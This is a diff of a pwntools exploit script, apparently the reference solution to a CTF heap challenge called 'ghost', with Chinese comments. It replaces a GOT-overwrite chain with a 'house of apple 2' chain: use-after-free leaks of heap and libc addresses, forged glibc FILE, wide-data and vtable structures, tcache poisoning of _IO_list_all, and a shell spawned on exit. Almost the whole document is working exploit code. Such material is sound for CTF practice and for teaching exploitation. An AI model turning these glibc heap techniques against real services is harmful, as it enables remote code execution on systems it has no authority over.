@@ -1,15 +1,18 @@
 #!/usr/bin/env python3
-"""ghost 参考解
+"""ghost 参考解（PIE + Full RELRO，house of apple 2）
 
-本地:  cd source && python3 ../writeup/solve.py
-远程:  python3 solve.py REMOTE 127.0.0.1 10006
+漏洞在"复制"：dup 直接浅拷贝 struct，两个槽位指向同一块 chunk；
+删掉副本后原槽位还留着野指针，UAF 读写就是这么回来的。
 
 利用链:
-  1. UAF 读 tcache 里的 safe-linking 指针  -> heap
-  2. 填满 tcache 后多 free 一个, 进 unsorted bin -> libc
-  3. tcache poisoning 把链表头指到 notes[14]
-  4. 伪造 notes[14] = {size, data}, 改 atoi@got 为 system
-  5. 下一次菜单输入 "/bin/sh" 直接进 shell
+  1. dup 出别名 -> del 副本 -> show 别名读 tcache fd (safe-linking)
+  2. 先占好三块堆, 后面用 edit 填伪造的 FILE / _IO_wide_data / 假 vtable
+  3. 填满 tcache 再多 free 一个 -> unsorted bin -> libc
+  4. tcache poisoning 把 _IO_list_all 改成假 FILE
+  5. 退出 -> _IO_flush_all_lockp -> _IO_wfile_overflow -> system("  sh;")
+
+本地:  cd source && python3 ../writeup/solve.py
+远程:  python3 solve.py REMOTE <host> <port>
 """
 import sys
 import time
@@ -23,9 +26,9 @@ BIN = './ghost'
 elf = ELF(BIN, checksec=False)
 libc = ELF('./libc.so.6', checksec=False)
 
-NOTES = 0x404080                # 附件 strip 过，地址由 objdump 得出
-ATOI_GOT = elf.got['atoi']
-MAIN_ARENA_BINS = 0x21ACE0      # main_arena + 0x60，固定 libc 里的偏移
+MAIN_ARENA_BINS = 0x21ACE0           # main_arena + 0x60
+IO_LIST_ALL = libc.symbols['_IO_list_all']
+IO_WFILE_JUMPS = libc.symbols['_IO_wfile_jumps']
 SYSTEM = libc.symbols['system']
 
 
@@ -42,28 +45,32 @@ def sync():
     io.recvuntil(b"> ")
 
 
-def add(i, sz, data):
+def add(i, sz, data, title=b"note"):
     io.sendline(b"1")
-    time.sleep(0.1)
+    time.sleep(0.05)
     io.sendline(str(i).encode())
-    io.recvuntil(b"size: ")
+    io.recvuntil("标题: ".encode())
+    io.sendline(title)
+    io.recvuntil("大小: ".encode())
     io.sendline(str(sz).encode())
-    io.recvuntil(b"content: ")
+    io.recvuntil("内容: ".encode())
     io.send(data)
     sync()
 
 
 def dele(i):
     io.sendline(b"2")
-    time.sleep(0.1)
+    time.sleep(0.05)
     io.sendline(str(i).encode())
     sync()
 
 
 def show(i, n):
     io.sendline(b"3")
-    time.sleep(0.1)
+    time.sleep(0.05)
     io.sendline(str(i).encode())
+    io.recvuntil("长度: ".encode())
+    io.recvline()
     data = io.recvn(n)
     io.recvline()
     sync()
@@ -72,72 +79,107 @@ def show(i, n):
 
 def edit(i, data):
     io.sendline(b"4")
-    time.sleep(0.1)
+    time.sleep(0.05)
     io.sendline(str(i).encode())
-    time.sleep(0.1)             # 别和 read_int 粘包
+    time.sleep(0.05)
     io.send(data)
     sync()
 
 
-io.recvuntil("记性不好的人".encode())
+def dup(src, dst):
+    io.sendline(b"6")
+    time.sleep(0.05)
+    io.sendline(str(src).encode())
+    io.recvuntil("目标槽位: ".encode())
+    io.sendline(str(dst).encode())
+    sync()
+
+
+def quit_ghost():
+    io.sendline(b"12")
+
+
+io.recvuntil("LADD".encode())
 sync()
 
-# ---------------------------------------------------------------- heap
-# chunk0 / chunk1 相邻，各 0x20。单独 free chunk0 后它在 tcache 里，
-# fd 位置存的是 chunk0 >> 12（safe-linking，next 为 NULL）。
-add(0, 0x20, b"A" * 0x20)
-add(1, 0x20, b"B" * 0x20)
-dele(0)
-mangled = u64(show(0, 0x20)[:8])
-log.info(f"chunk0 >> 12 = {mangled:#x}")
+# ------------------------------------------------------- heap：别名 + UAF
+add(0, 0x20, b"A" * 0x20, b"a")
+add(1, 0x20, b"B" * 0x20, b"b")
 
-# ---------------------------------------------------------------- libc
-# 0x100 的 chunk 实际大小 0x110。tcache 一个 size 最多 7 个，
-# 先 free 7 个塞满，第 8 个就会进 unsorted bin，fd/bk 是 main_arena 里的地址。
-# 后面再放一个 guard，防止它和 top 合并。
-for i in range(2, 10):
+dup(0, 2)
+dele(2)                            # 副本释放，槽位 0 还指着
+dup(1, 3)
+dele(3)
+
+mangled = u64(show(0, 0x20)[:8])   # chunk0 >> 12
+u0 = u64(show(1, 0x20)[:8]) ^ mangled
+u1 = u0 + 0x30
+log.success(f"chunk0 = {u0:#x}  chunk1 = {u1:#x}")
+
+# --------------------------------------- 先占住伪造结构用的三块堆（地址固定）
+fake_file = u0 + 0x60              # 0xF0 的 chunk
+fake_wide = u0 + 0x150             # 0x100 的 chunk
+fake_vt = u0 + 0x250               # 0x90 的 chunk
+add(4, 0xE0, b"F" * 0xE0)
+add(5, 0xF8, b"W" * 0xF8)
+add(6, 0x80, b"V" * 0x80)
+
+# ------------------------------------------------------------- libc leak
+for i in range(7, 15):
     add(i, 0x100, b"C" * 0x100)
-add(10, 0x100, b"guard")
-for i in range(2, 9):
-    dele(i)
-dele(9)
-fd = u64(show(9, 0x100)[:8])
+add(15, 0x100, b"guard")           # 防止和 top 合并
+
+for i in range(7, 14):
+    dup(i, 20)
+    dele(20)                       # 前 7 个塞满 tcache
+
+dup(14, 20)
+dele(20)                           # 第 8 个进 unsorted bin
+
+fd = u64(show(14, 0x100)[:8])
 libc_base = fd - MAIN_ARENA_BINS
 system = libc_base + SYSTEM
-log.success(f"unsorted fd = {fd:#x}")
-log.success(f"libc base = {libc_base:#x}, system = {system:#x}")
+io_list_all = libc_base + IO_LIST_ALL
+wfile_jumps = libc_base + IO_WFILE_JUMPS
+log.success(f"libc_base = {libc_base:#x}  system = {system:#x}")
 
-# ------------------------------------------------------- 完整 heap 地址
-# 再把 chunk1 free 掉，此时它位于链头：
-#   fd = chunk0 ^ (chunk1 >> 12)
-# 两个 chunk 在同一页，所以 chunk1 >> 12 == chunk0 >> 12 == mangled。
-dele(1)
-fd1 = u64(show(1, 0x20)[:8])
-chunk0 = fd1 ^ mangled
-chunk1 = chunk0 + 0x30
-log.success(f"chunk0 = {chunk0:#x}, chunk1 = {chunk1:#x}")
+# --------------------------------------------------------- 伪造 FILE 结构
+file_payload = bytearray(0xE0)
+file_payload[0x00:0x08] = b"  sh;\x00\x00\x00"   # _flags 同时充当命令串
+file_payload[0x20:0x28] = p64(0)                  # _IO_write_base
+file_payload[0x28:0x30] = p64(1)                  # _IO_write_ptr
+file_payload[0x68:0x70] = p64(0)                  # _chain
+file_payload[0xA0:0xA8] = p64(fake_wide)          # _wide_data
+file_payload[0xC0:0xC4] = p32(0)                  # _mode
+file_payload[0xD8:0xE0] = p64(wfile_jumps)        # vtable
 
-# ------------------------------------------------------- tcache poison
-# 此时 tcache[0x30] 里是 chunk1 -> chunk0，count = 2。
-# 改链头 chunk1 的 fd，让它指向 notes[14]。
-# 之后两次 add：先拿 chunk1（count 1），再落到 notes[14]（count 0）。
-target = NOTES + 14 * 0x10
-edit(1, p64(target ^ (chunk1 >> 12)))
-add(11, 0x20, b"X" * 0x20)                 # 弹掉 chunk1
-add(14, 0x20, p64(8) + p64(ATOI_GOT))      # 落到 notes[14]，伪造 {size, data}
+wide_payload = bytearray(0xF8)
+wide_payload[0x18:0x20] = p64(0)                  # _IO_write_base
+wide_payload[0x20:0x28] = p64(1)                  # _IO_write_ptr
+wide_payload[0x30:0x38] = p64(0)                  # _IO_buf_base
+wide_payload[0xE0:0xE8] = p64(fake_vt)            # _wide_vtable
 
-# ------------------------------------------------------- 改 atoi@got
-# notes[14] 现在是 {8, atoi@got}，edit(14) 就是往 atoi@got 写 8 字节
-edit(14, p64(system))
-log.success("atoi@got -> system")
+vt_payload = bytearray(0x80)
+vt_payload[0x68:0x70] = p64(system)               # __doallocate
 
-# 下一次菜单读入会调用 atoi("/bin/sh")，也就是 system("/bin/sh")
-io.sendline(b"/bin/sh")
+edit(4, bytes(file_payload))
+edit(5, bytes(wide_payload))
+edit(6, bytes(vt_payload))
+log.success(f"fake FILE @ {fake_file:#x}, wide @ {fake_wide:#x}, vt @ {fake_vt:#x}")
+
+# ------------------------------------------- tcache poisoning -> _IO_list_all
+edit(1, p64(io_list_all ^ (u1 >> 12)))
+add(24, 0x20, b"X" * 0x20)                        # 先弹掉 chunk1
+add(25, 0x20, p64(fake_file) + p64(0) * 3)        # 落到 _IO_list_all
+log.success("_IO_list_all -> fake FILE")
+
+# ------------------------------------------------------------------- 触发
+quit_ghost()
 time.sleep(0.3)
-io.sendline(b"cat /flag")
-time.sleep(0.5)
 
 if args.INTERACTIVE:
     io.interactive()
 else:
+    io.sendline(b"cat /flag")
+    time.sleep(0.5)
     print(io.recvrepeat(2).decode(errors="replace"), end="")
